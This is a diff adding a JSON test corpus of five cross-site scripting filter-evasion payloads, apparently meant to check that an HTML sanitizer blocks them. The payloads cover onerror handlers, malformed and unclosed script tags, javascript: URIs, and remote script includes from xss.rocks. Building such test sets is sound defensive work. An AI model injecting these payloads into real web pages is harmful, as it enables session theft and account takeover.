@@ -1,0 +1,61 @@
+{
+  "class": "allowlist-bypass",
+  "description": "Classic filter-evasion shapes that defeat naive tag/attribute allowlists: event handlers, malformed and unclosed script tags.",
+  "entries": [
+    {
+      "id": "AB-001",
+      "payload": "<img src=x onerror=alert(1)>",
+      "class": "allowlist-bypass",
+      "cwe": "CWE-79",
+      "reference": "OWASP XSS Filter Evasion Cheat Sheet, sections 'On Error Alert' / 'IMG onerror and JavaScript Alert Encode'",
+      "reference_type": "class-derived",
+      "expected_behavior": "block",
+      "dangerous": true,
+      "notes": "Canonical event-handler payload: img is allowlisted almost everywhere, so attribute policy is what must carry the weight."
+    },
+    {
+      "id": "AB-002",
+      "payload": "<SCRIPT SRC=\"http://xss.rocks/xss.js\"></SCRIPT>",
+      "class": "allowlist-bypass",
+      "cwe": "CWE-79",
+      "reference": "OWASP XSS Filter Evasion Cheat Sheet, section 'Basic XSS Test Without Filter Evasion' (remote script include class)",
+      "reference_type": "class-derived",
+      "expected_behavior": "block",
+      "dangerous": true,
+      "notes": "Uppercase tag names defeat case-sensitive allowlist lookups; remote include needs no inline script body."
+    },
+    {
+      "id": "AB-003",
+      "payload": "<<SCRIPT>alert(\"XSS\");//<</SCRIPT>",
+      "class": "allowlist-bypass",
+      "cwe": "CWE-79",
+      "reference": "OWASP XSS Filter Evasion Cheat Sheet, section 'Extraneous Open Brackets'",
+      "reference_type": "class-derived",
+      "expected_behavior": "block",
+      "dangerous": true,
+      "notes": "The stray leading < is dropped by browsers, so a filter that only matches '<script' at string start misses the vector that the browser still executes."
+    },
+    {
+      "id": "AB-004",
+      "payload": "<SCRIPT SRC=http://xss.rocks/xss.js?<B>",
+      "class": "allowlist-bypass",
+      "cwe": "CWE-79",
+      "reference": "OWASP XSS Filter Evasion Cheat Sheet, section 'No Closing Script Tags'",
+      "reference_type": "class-derived",
+      "expected_behavior": "block",
+      "dangerous": true,
+      "notes": "No closing script tag: everything to EOF is script content. Parsers that require a closed element can disagree about what is element and what is text."
+    },
+    {
+      "id": "AB-005",
+      "payload": "<IMG SRC=\"javascript:alert('XSS');\">",
+      "class": "allowlist-bypass",
+      "cwe": "CWE-79",
+      "reference": "OWASP XSS Filter Evasion Cheat Sheet, section 'Malformed IMG Tags' (javascript: in image src)",
+      "reference_type": "class-derived",
+      "expected_behavior": "block",
+      "dangerous": true,
+      "notes": "javascript: URI in an image src; legacy browsers executed it, modern ones still resolve the scheme. src must be scheme-checked like href."
+    }
+  ]
+}
